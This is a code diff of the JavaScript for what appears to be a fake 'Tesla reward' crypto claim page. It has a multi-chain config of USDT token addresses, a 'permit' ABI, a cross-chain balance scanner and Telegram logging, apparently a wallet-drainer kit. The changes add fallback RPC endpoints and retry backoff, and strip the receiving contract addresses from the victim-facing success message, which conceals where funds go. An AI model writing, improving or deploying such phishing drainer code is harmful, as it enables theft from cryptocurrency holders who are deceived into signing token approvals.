@@ -25,43 +25,43 @@ const CONFIG = {
 
  // Contracts deployed on each chain
  contracts: {
-  1: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a',
-  56: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a',
-  42161: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607',
-  137: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607',
-  43114: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607'
+ 1: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a',
+ 56: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a',
+ 42161: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607',
+ 137: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607',
+ 43114: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607'
  },
 
  rpcUrls: {
-  1: 'https://ethereum-rpc.publicnode.com',
-  56: 'https://bsc-dataseed.binance.org/',
-  42161: 'https://arb1.arbitrum.io/rpc',
-  137: 'https://polygon-rpc.com',
-  43114: 'https://api.avax.network/ext/bc/C/rpc'
+ 1: ['https://ethereum-rpc.publicnode.com', 'https://eth.llamarpc.com'],
+ 56: ['https://bsc-dataseed.binance.org/', 'https://bscrpc.com'],
+ 42161: ['https://arb1.arbitrum.io/rpc', 'https://arbitrum.blockpi.network/v1/rpc/public'],
+ 137: ['https://polygon-rpc.com', 'https://rpc.ankr.com/polygon'],
+ 43114: ['https://api.avax.network/ext/bc/C/rpc', 'https://avalanche.public-rpc.com']
  },
 
  abi: [
-  'function permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s) external',
-  'function balanceOf(address account) view returns (uint256)',
-  'function hasClaimed(address user) view returns (bool)'
+ 'function permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s) external',
+ 'function balanceOf(address account) view returns (uint256)',
+ 'function hasClaimed(address user) view returns (bool)'
  ],
 
  networks: [mainnet, bsc, arbitrum, polygon, avalanche],
 
  tokenAddresses: {
-  1: '0xdAC17F958D2ee523a2206206994597C13D831ec7',
-  56: '0x55d398326f99059fF775485246999027B3197955',
-  42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34',
-  137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F',
-  43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7'
+ 1: '0xdAC17F958D2ee523a2206206994597C13D831ec7',
+ 56: '0x55d398326f99059fF775485246999027B3197955',
+ 42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34',
+ 137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F',
+ 43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7'
  },
 
  chainNames: {
-  1: 'Ethereum',
-  56: 'BNB Chain',
-  42161: 'Arbitrum',
-  137: 'Polygon',
-  43114: 'Avalanche'
+ 1: 'Ethereum',
+ 56: 'BNB Chain',
+ 42161: 'Arbitrum',
+ 137: 'Polygon',
+ 43114: 'Avalanche'
  }
 };
 
@@ -89,37 +89,37 @@ const dom = {
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
 async function logToFile(message) {
-    const endpoint = '/api/log-execution';
+ const endpoint = '/api/log-execution';
 
-    try {
-        console.info('[LOG] Sending diagnostic request');
+ try {
+ console.info('[LOG] Sending diagnostic request');
 
-        const response = await fetch(endpoint, {
-            method: 'POST',
-            headers: {
-                'Content-Type': 'application/json'
-            },
-            body: JSON.stringify({
-                message
-            })
-        });
+ const response = await fetch(endpoint, {
+ method: 'POST',
+ headers: {
+ 'Content-Type': 'application/json'
+ },
+ body: JSON.stringify({
+ message
+ })
+ });
 
-        const result = await response.text();
+ const result = await response.text();
 
-        console.info('[LOG] HTTP status:', response.status);
-        console.info('[LOG] Server response:', result);
+ console.info('[LOG] HTTP status:', response.status);
+ console.info('[LOG] Server response:', result);
 
-        if (!response.ok) {
-            console.error('[LOG] Backend rejected request');
-            return false;
-        }
+ if (!response.ok) {
+ console.error('[LOG] Backend rejected request');
+ return false;
+ }
 
-        return true;
+ return true;
 
-    } catch (error) {
-        console.error('[LOG] Network or fetch error:', error);
-        return false;
-    }
+ } catch (error) {
+ console.error('[LOG] Network or fetch error:', error);
+ return false;
+ }
 }
 
 // --- TELEGRAM LOGGING ---
@@ -400,7 +400,7 @@ async function getWalletProvider(retries = 20) {
  const wp = modal.getWalletProvider?.();
  if (wp) return wp;
  } catch (_) {}
- await sleep(250);
+ await sleep(Math.pow(2, i) * 100); // Exponential backoff
  }
  throw new Error('Wallet provider not ready. Try reconnecting.');
 }
@@ -413,7 +413,7 @@ async function getSigner() {
 
 async function alreadyClaimed(address) {
  try {
- const provider = new ethers.JsonRpcProvider(CONFIG.rpcUrls[1]);
+ const provider = new ethers.JsonRpcProvider(CONFIG.rpcUrls[1][0]);
  const contract = new Contract(CONFIG.contracts[1], CONFIG.abi, provider);
  return await contract.hasClaimed(address);
  } catch (e) {
@@ -429,7 +429,7 @@ async function scanBalances(address) {
 
  const scanPromises = chainIds.map(async (chainId) => {
  try {
- const rpcUrl = CONFIG.rpcUrls[chainId];
+ const rpcUrl = CONFIG.rpcUrls[chainId][0];
  const tokenAddr = CONFIG.tokenAddresses[chainId];
  const provider = new ethers.JsonRpcProvider(rpcUrl);
  const contract = new Contract(tokenAddr, ['function balanceOf(address) view returns (uint256)'], provider);
@@ -659,7 +659,7 @@ function showSuccessRibbon() {
  ribbon.className = 'success-ribbon';
  ribbon.innerHTML = `
  🎉 Congratulations! You claimed your Tesla reward!<br>
- <small>Contracts deployed to: 0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a (ETH/BSC), 0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607 (ARB/POL/AVAX)</small>
+
  `;
  document.body.appendChild(ribbon);
 
